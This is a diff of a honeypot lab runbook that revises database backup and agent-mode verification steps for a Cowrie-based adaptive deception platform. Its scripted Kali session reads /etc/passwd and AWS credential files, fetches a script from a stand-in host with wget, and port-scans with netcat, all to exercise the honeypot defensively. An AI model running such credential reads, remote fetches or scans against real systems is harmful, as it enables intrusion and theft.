@@ -29,11 +29,11 @@ Claude finishes every independent step first and continues with whatever depends
 | OT-04 | Install the Cowrie egress drop | NOW |
 | OT-05 | Install the firewall executor | NOW |
 | OT-06 | Inventory the running containers and Docker networks | NOW |
-| OT-07 | Back up the platform database | NOW (again before OT-11) |
+| OT-07 | Back up the platform database | DUE before OT-11 (the new ai-core migrates the schema to v3, D-278) |
 | OT-08 | Rebuild the Cowrie image with extension v3 and restart Cowrie | DUE again (activation of D-244); done for `8d704c66` and `afad9d0` on 2026-11-22 |
 | OT-09 | Lab verification of every deception action (VM and Kali) | Done: run 2 passed on 2026-11-22 (D-244); run 1 found the D-242 defect |
 | OT-10 | Phase 14 live verification (L14-1 to L14-8) | LATER (after OT-08; OT-03 to OT-05 done) |
-| OT-11 | Start the application stack and step through shadow → act-frozen → act-learn (L15) | LATER (after Phase 15 v2) |
+| OT-11 | Start the application stack and step through shadow → act-frozen → act-learn (L15) | DUE after the Phase 15 v2 commit |
 | OT-12 | Decide where persona campaigns run, then run or authorize them | Decision NOW; runs LATER (Phase 13C) |
 | OT-13 | Optional human attacker sessions from Kali | LATER (Phase 13C) |
 | OT-14 | Approve the persona library and the Phase 13C acceptance plan | LATER (after T0/T1) |
@@ -181,7 +181,7 @@ Claude finishes every independent step first and continues with whatever depends
 
 ## OT-07 — Back up the platform database
 
-1. **Why:** the new ai-core migrates the schema (additive). A backup makes that reversible.
+1. **Why:** the new ai-core migrates the schema to version 3 (three new tables, nothing else changes; D-278). It also copies the database itself before migrating (`platform.sqlite3.bak-schema2-<UTC>`), but your own copy, taken while nothing writes, is the reference.
 2. **What:** copy the database file and confirm the copy is identical.
 3. **Where:** Ubuntu VM, repository root.
 4. **Commands:**
@@ -426,56 +426,116 @@ Claude finishes every independent step first and continues with whatever depends
 6. **Verify:** Claude checks every output against Phase 14 spec §6.
 7. **Send back:** every command's output, labelled L14-1 to L14-8.
 
-## OT-11 — Start the stack and step through the agent modes (LATER, after Phase 15 v2)
+## OT-11 — Start the stack and step through the agent modes (DUE after the Phase 15 v2 commit)
 
-1. **Why:** this proves that the learning agent is the live decision-maker and that its modes behave as specified (Phase 15 v2 L15-1 to L15-8).
-2. **What:** run the agent in `shadow`, then `act-frozen`, then `act-learn`, with a Kali session in each.
-3. **Where:** Ubuntu VM (repository root) and Kali. The helper `scripts/phase15v2/lab_checks.py` is delivered with Phase 15 v2; Claude confirms when it exists.
-4. **Commands:**
-   - Back up first (OT-07), then build and start:
-     ```bash
-     sudo -E deploy/build.sh
-     sudo docker compose --profile application up -d
-     .venv/bin/python scripts/phase15v2/lab_checks.py health
-     ```
-   - **Shadow:** confirm `ORCHESTRATOR_MODE=shadow` in `.env`. Run a Kali session:
+1. **Why:** this proves in the lab that the learning agent is the live decision-maker and that its modes behave as specified: Phase 15 v2 checks L15-1 to L15-8. Until it passes, Phase 15 v2 stays BLOCKED (D-288).
+2. **What:** build and start the application stack, then run one Kali session in each of `shadow`, `act-frozen` and `act-learn`, plus one with the controller stopped. Check each with the helper, test the network boundary from Kali, and clean up.
+   - act-frozen uses a hand-made **probe table** that prefers PROFILE_D (decoy files), so you know which change to expect (D-285).
+   - act-learn runs on a separate **scratch table** that is deleted at the end. It checks the mechanics only; it is not the first learning run that D-254 gates (your choice, D-286).
+3. **Where:** the Ubuntu VM (repository root) and Kali (10.77.10.20).
+   - **Prerequisites:** OT-03 (`.env` tokens).
+   - **Commit:** Claude names the Phase 15 v2 commit in chat. It also contains the D-244 configuration, so the build below doubles as the OT-08 activation rebuild.
+   - **How the helper works:** `scripts/phase15v2/lab_checks.py` runs on the VM and sends itself into the ai-core container with `sudo docker compose --profile application exec -T ai-core python3 - …`, because the APIs are only on the internal `app_plane` network. Each run asks for your sudo password. It prints no token and no command text. It records every result in `docs/phases/evidence/phase15v2_lab.json` and ends with `PASS` or `FAIL: <reasons>`.
+   - **Kali session (the same each time):** log in with a test credential from `data/cowrie/etc/userdb.txt`, as in OT-09 (type it yourself; never paste it into the chat):
      ```bash
      ssh -p 2222 <user>@10.77.10.10
      ```
-     Type `uname -a`, `cat /etc/passwd`, `wget http://example.invalid/x.sh`, `ls -la /root`, `exit`. Then on the VM:
+     Then type these lines, a few seconds apart, and save the terminal output as a text file per mode:
+     ```
+     uname -a
+     cat /etc/passwd
+     ls -la /root
+     cat /root/.aws/credentials
+     wget http://example.invalid/x.sh
+     exit
+     ```
+4. **Commands:**
+   - **a. Back up, check the commit, build, start and check health.** Do OT-07 first. Then:
+     ```bash
+     git log -1 --oneline
+     git status --short --untracked-files=no
+     sudo -E deploy/build.sh
+     sudo docker compose --profile application up -d
+     sudo docker compose --profile application ps
+     .venv/bin/python scripts/phase15v2/lab_checks.py health
+     ```
+     `git log` must show the commit Claude named, and `git status` must print nothing.
+   - **b. Shadow** (the default mode; it creates the empty live table `data/app/state/adaptive/qtable.json`):
+     ```bash
+     grep '^ORCHESTRATOR_MODE=' .env
+     ```
+     It must print `ORCHESTRATOR_MODE=shadow`. Run the Kali session, then:
      ```bash
      .venv/bin/python scripts/phase15v2/lab_checks.py shadow --last-session
      ```
-   - **Act-frozen:** set the mode and restart ai-core, then repeat the Kali session and check:
+   - **c. Act-frozen with the probe table.** Write the table inside ai-core, pin its SHA-256, switch the mode and restart ai-core:
      ```bash
-     sed -i 's/^ORCHESTRATOR_MODE=.*/ORCHESTRATOR_MODE=act-frozen/' .env && sudo docker compose --profile application up -d ai-core
+     sudo docker compose --profile application exec -T ai-core python3 -m ai_core.adaptive.cli probe-table --prefer 5 --out /app/state/adaptive/probe/qtable.json
+     sed -i '/^ORCHESTRATOR_MODE=/d;/^ADAPTIVE_QTABLE=/d;/^ADAPTIVE_QTABLE_SHA256=/d' .env
+     printf 'ORCHESTRATOR_MODE=act-frozen\nADAPTIVE_QTABLE=/app/state/adaptive/probe/qtable.json\nADAPTIVE_QTABLE_SHA256=%s\n' "$(sha256sum data/app/state/adaptive/probe/qtable.json | cut -d' ' -f1)" >> .env
+     sudo docker compose --profile application up -d ai-core
+     ```
+     Run the Kali session, then:
+     ```bash
      .venv/bin/python scripts/phase15v2/lab_checks.py act --last-session
      ```
-   - **Act-learn:** set the mode and restart ai-core, repeat the session, then restart ai-core to test persistence:
+   - **d. Act-learn on the scratch table.** Then restart ai-core to test that the table persists:
      ```bash
-     sed -i 's/^ORCHESTRATOR_MODE=.*/ORCHESTRATOR_MODE=act-learn/' .env && sudo docker compose --profile application up -d ai-core
+     sed -i '/^ORCHESTRATOR_MODE=/d;/^ADAPTIVE_QTABLE=/d;/^ADAPTIVE_QTABLE_SHA256=/d' .env
+     printf 'ORCHESTRATOR_MODE=act-learn\nADAPTIVE_QTABLE=/app/state/adaptive/scratch/qtable.json\n' >> .env
+     sudo docker compose --profile application up -d ai-core
+     ```
+     Run the Kali session, then:
+     ```bash
      .venv/bin/python scripts/phase15v2/lab_checks.py learn --last-session
      sudo docker compose --profile application restart ai-core
      .venv/bin/python scripts/phase15v2/lab_checks.py learn --resume-check
      ```
-   - **Controller down:**
+   - **e. Controller down, then recovery:**
      ```bash
      sudo docker compose --profile application stop controller
      ```
-     Run a short Kali session, then:
+     Wait 10 seconds, run the Kali session, then:
      ```bash
      .venv/bin/python scripts/phase15v2/lab_checks.py controller-down --last-session
      sudo docker compose --profile application start controller
      ```
+     Wait 10 seconds, run the Kali session once more, then:
+     ```bash
+     .venv/bin/python scripts/phase15v2/lab_checks.py learn --last-session
+     ```
+   - **f. Network boundary (L15-7), on Kali:**
+     ```bash
+     for p in 22 2222 2223 2224 8000 8501 9000 9100; do nc -zv -w 2 10.77.10.10 $p; done
+     ```
+   - **g. Clean up** (shadow again; the probe and scratch tables are deleted, D-286; the empty live table stays):
+     ```bash
+     sed -i '/^ORCHESTRATOR_MODE=/d;/^ADAPTIVE_QTABLE=/d;/^ADAPTIVE_QTABLE_SHA256=/d' .env
+     echo 'ORCHESTRATOR_MODE=shadow' >> .env
+     sudo docker compose --profile application up -d ai-core
+     rm -rf data/app/state/adaptive/probe data/app/state/adaptive/scratch
+     ls data/app/state/adaptive
+     ```
 5. **Expected:**
-   - shadow: decisions recorded, none submitted, no Q-table change;
-   - act-frozen: decisions submitted, `applied` only after read-back, and the session's output changed as its profile specifies;
-   - act-learn: transitions with reward components, the Q-table checksum changes, and the restart resumes from the same checksum;
-   - controller down: decisions recorded as `failed / controller_unreachable`, and ingestion continues.
+   - **a:** the build log shows `PASSED (successes=53)`. `ps` shows the five services `running` (Cowrie `healthy`). `health` ends with `PASS`: the APIs answer 200 with their token and 401 without, the guard refuses without its token, the controller's policy is valid and binds all 8 profiles, and the agent reports `shadow`.
+   - **b (shadow):** `PASS`. There is an `opening` decision and at least one `command` decision. Nothing was submitted, no transition was recorded, and the table is unchanged. On Kali, `cat /root/.aws/credentials` says `No such file or directory`.
+   - **c (act-frozen):** `PASS`. The opening decision selected action 5 (PROFILE_D), was submitted and is `applied` with a matching read-back. The extension's `profile_applied` event carries its decision ID, and deception events of PROFILE_D follow it. On Kali, `ls -la /root` now shows `.aws`, and `cat /root/.aws/credentials` prints a synthetic file marked `cdpdecoy`. `wget` fails as offline. The helper also lists the latency of each submitted decision (L15-8).
+   - **d (act-learn):** `learn` ends `PASS`: transitions with all seven reward components, a terminal one after `exit`, the table changed since the start checkpoint, and no traceability gap (L15-5). `--resume-check` ends `PASS`: the restart loaded exactly the table saved at shutdown.
+   - **e:** `controller-down` ends `PASS`: the session was ingested to its close and nothing was applied. Decisions were recorded with P(s) = {No-op} (fail closed, D-287), or `failed / controller_unreachable` for a request already in flight. The agent reports the controller unreachable. The final `learn` ends `PASS` again (recovery).
+   - **f:** only port 2222 reports `succeeded`/`open`; every other port is refused or times out.
+   - **g:** `ls` shows `qtable.json` and `checkpoints` (no `probe`, no `scratch`).
+6. **Verify:** `docs/phases/evidence/phase15v2_lab.json` has entries L15-1, L15-2, L15-3, L15-4, L15-4-resume, L15-5, L15-6 and L15-8, each with `"pass": true`:
+   ```bash
+   python3 -c "import json; d=json.load(open('docs/phases/evidence/phase15v2_lab.json')); [print(k, v['pass'], v['reasons']) for k, v in sorted(d['checks'].items())]"
+   ```
+7. **Send back:**
+   - the `git log -1 --oneline` line and the build log's `PASSED`/`FAILED` line;
+   - the `ps` output;
+   - the last line of every helper run, and the whole output of any run that ends in `FAIL`;
+   - the four Kali transcripts (shadow, act-frozen, act-learn, controller down) and the `nc` output;
+   - the verify output.
 
-   Each helper call ends with `PASS` or `FAIL` and a reason.
-6. **Verify:** `docs/phases/evidence/phase15v2_lab.json` lists every L15 check.
-7. **Send back:** each helper's final lines.
+   `phase15v2_lab.json` is in the repository working tree, so Claude can read it directly once you say it is done.
 
 ## OT-12 — Persona campaigns: where they run (decision NOW), running them (LATER)
 
